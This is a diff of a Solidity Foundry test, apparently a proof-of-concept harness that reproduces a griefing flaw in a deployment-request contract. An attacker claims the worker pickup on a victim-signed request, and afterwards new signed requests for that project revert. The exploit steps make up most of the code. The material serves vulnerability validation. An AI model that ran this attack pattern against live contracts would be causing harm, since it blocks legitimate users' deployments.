@@ -1,64 +1,67 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_509_L02_r1 is ExhibitHarness {
-    bytes32 constant PROJ_A = keccak256("projA");
-    bytes32 constant PROJ_B = keccak256("projB");
-    string constant PROPOSAL = "base64ProposalData";
-    string constant SERVER = "https://server.example";
-    uint256 constant OWNER_PK = 0xA11CE;
-    bytes4 constant SUBMIT_SEL = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+    uint256 private constant PK = 0xA11CE;
+    string private constant SERVER_URL = "app.crestal.network";
+    bytes4 private constant SIG_SELECTOR =
+        bytes4(keccak256("createProjectIDAndDeploymentRequestWithSig(bytes32,string,string,bytes)"));
+
+    address private victim;
+    address private attacker;
+
+    function _sign(bytes32 projectId, string memory proposal) internal view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, proposal, SERVER_URL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        return abi.encodePacked(r, s, v);
+    }
+
+    function _probeSigned(bytes32 projectId, string memory proposal) internal returns (bool) {
+        bytes memory sig = _sign(projectId, proposal);
+        bytes memory data = abi.encodeWithSelector(SIG_SELECTOR, projectId, proposal, SERVER_URL, sig);
+        vm.prank(attacker);
+        return _probe("signedDeploymentRequest", address(blueprint), data);
+    }
+
+    function _submitSigned(bytes32 projectId, string memory proposal) internal returns (bytes32) {
+        bytes memory sig = _sign(projectId, proposal);
+        vm.prank(attacker);
+        return blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, proposal, SERVER_URL, sig);
+    }
 
     function exploit() internal override {
-        _impact("token_decimals", 18);
+        victim = vm.addr(PK);
+        attacker = address(0xB0B);
 
-        address owner = vm.addr(OWNER_PK);
-        address relayer = address(0xCAFE);
-        address goodWorker = address(0x600D);
-        address badWorker = address(0xBAD);
-
-        _victim(owner);
-        _victim(goodWorker);
-        _attacker(badWorker);
+        _victim(victim);
+        _attacker(attacker);
         _protocol(address(blueprint));
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
-        // Setup: owner creates project A + open deployment request
-        bytes32 reqA = _createOpenRequest(owner, PROJ_A);
-
-        // Probe before: legitimate worker picks up request A
-        bytes memory dataBefore = abi.encodeWithSelector(SUBMIT_SEL, PROJ_A, reqA);
-        vm.prank(goodWorker);
-        bool okBefore = _probe("workerPickup", address(blueprint), dataBefore);
+        // Before probe: a legitimate signed deployment request for a fresh project succeeds.
+        bytes32 projectA = keccak256("projectA");
+        bool okBefore = _probeSigned(projectA, "proposalA");
         assertTrue(okBefore, "before probe failed");
 
-        // Attack: relayer submits owner-signed request for project B; bad worker grabs it
-        bytes32 reqB = _submitSignedRequest(relayer, PROJ_B);
-        vm.prank(badWorker);
-        bool accepted = blueprint.submitDeploymentRequest(PROJ_B, reqB);
-        assertTrue(accepted, "bad worker pickup failed");
+        // Attack: relayer submits owner-signed request for project B, then malicious worker picks it up.
+        bytes32 projectB = keccak256("projectB");
+        bytes32 requestID = _submitSigned(projectB, "proposalB");
 
-        // Probe after: intended worker tries to pick up fresh request B -> reverts
-        bytes memory dataAfter = abi.encodeWithSelector(SUBMIT_SEL, PROJ_B, reqB);
-        vm.prank(goodWorker);
-        bool okAfter = _probe("workerPickup", address(blueprint), dataAfter);
-        assertFalse(okAfter, "after probe should revert");
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(projectB, requestID);
 
-        // Confirm request B is stuck in Pickup with the malicious worker
-        (, address worker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(worker, badWorker, "worker not badWorker");
-    }
+        // After probe: a fresh signed deployment request for the same project must now be blocked.
+        bool okAfter = _probeSigned(projectB, "proposalB2");
+        assertFalse(okAfter, "after probe succeeded");
 
-    function _createOpenRequest(address owner, bytes32 projectId) private returns (bytes32) {
-        vm.prank(owner);
-        return blueprint.createProjectIDAndDeploymentRequest(projectId, PROPOSAL, SERVER);
-    }
-
-    function _submitSignedRequest(address relayer, bytes32 projectId) private returns (bytes32) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, PROPOSAL, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(OWNER_PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        vm.prank(relayer);
-        return blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, PROPOSAL, SERVER, sig);
+        // The claimed root cause is that requestDeploymentID is non-zero.
+        // If the vulnerability exists, the fresh request must revert with that specific reason.
+        bytes memory sigB2 = _sign(projectB, "proposalB2");
+        vm.prank(attacker);
+        vm.expectRevert("deployment requestID already exists");
+        blueprint.createProjectIDAndDeploymentRequestWithSig(projectB, "proposalB2", SERVER_URL, sigB2);
     }
 }
